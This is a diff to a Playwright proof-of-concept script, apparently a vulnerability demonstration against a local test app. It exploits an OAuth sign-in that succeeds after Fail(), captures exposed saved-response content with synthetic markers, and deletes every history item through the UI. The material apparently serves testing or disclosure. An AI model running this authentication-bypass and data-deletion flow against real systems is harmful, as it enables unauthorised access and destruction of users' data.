@@ -19,14 +19,14 @@ async function evidence(name, content) {
 }
 
 try {
-  // START: the ordinary OAuth authorization surface reached from the protected product route.
+  // START: ordinary OAuth authorization reached from the protected product route.
   await page.goto(`${baseUrl}/history`, { waitUntil: 'domcontentloaded' });
   await page.waitForURL(url => url.hostname === '127.0.0.1' && url.port === '7001');
   await page.getByRole('heading', { name: 'Authorize CompanionApp' }).waitFor();
   await page.getByText('outsider-researcher').waitFor();
   await page.screenshot({ path: path.join(output, '01-start.png'), fullPage: true });
 
-  // EXPLOIT: normal OAuth approval; ASP.NET Core is expected to sign in even after the app calls Fail().
+  // EXPLOIT: normal OAuth approval; the app calls Fail(), but ASP.NET Core signs in.
   await page.getByRole('button', { name: 'Authorize application' }).click();
   await page.waitForURL('**/history', { timeout: 30_000 });
   await page.getByRole('heading', { name: 'History' }).waitFor();
@@ -51,9 +51,13 @@ try {
     throw new Error(`Expected 25 product history records, found ${await rows.count()}.`);
   }
 
-  await rows.first().click();
-  const details = page.locator('.request-details-panel:visible');
-  await details.waitFor();
+  // HistoryPage deliberately opens RequestDetailsPopup after a 1.5 s hover.
+  const firstRow = rows.first();
+  await firstRow.scrollIntoViewIfNeeded();
+  await firstRow.hover();
+  await page.waitForTimeout(1800);
+  const details = firstRow.locator('.request-details-panel');
+  await details.waitFor({ state: 'visible', timeout: 10_000 });
   const detailsText = await details.innerText();
   if (!detailsText.includes('SYNTHETIC_ORG_EXPORT_')) {
     throw new Error('Full saved response content was not exposed in the product history details panel.');
@@ -61,21 +65,27 @@ try {
   await page.screenshot({ path: path.join(output, '02-exploit.png'), fullPage: true });
   await evidence('exposed-history-details.txt', detailsText);
 
-  // RESULT: use the product's actual history controls to delete the complete saved request set.
+  // RESULT: use the product's actual history controls to delete the complete set.
   await page.goto(`${baseUrl}/investigator`, { waitUntil: 'networkidle' });
   await page.getByText('Request history').waitFor();
 
   let deleted = 0;
   while (true) {
-    const deleteButtons = page.locator('button[aria-label^="Delete history item"]');
+    const selector = 'button[aria-label^="Delete history item"]';
+    const deleteButtons = page.locator(selector);
     const count = await deleteButtons.count();
     if (count === 0) break;
 
-    const first = deleteButtons.first();
-    await first.click();
-    await page.locator('button.history-delete.confirm').first().click();
+    await deleteButtons.first().click({ force: true });
+    const confirm = page.locator('button.history-delete.confirm').first();
+    await confirm.waitFor({ state: 'attached' });
+    await confirm.click({ force: true });
+    await page.waitForFunction(
+      ({ selector, expected }) => document.querySelectorAll(selector).length === expected,
+      { selector, expected: count - 1 },
+      { timeout: 10_000 },
+    );
     deleted += 1;
-    await page.waitForTimeout(100);
 
     if (deleted > 30) throw new Error('Delete loop exceeded safety bound.');
   }
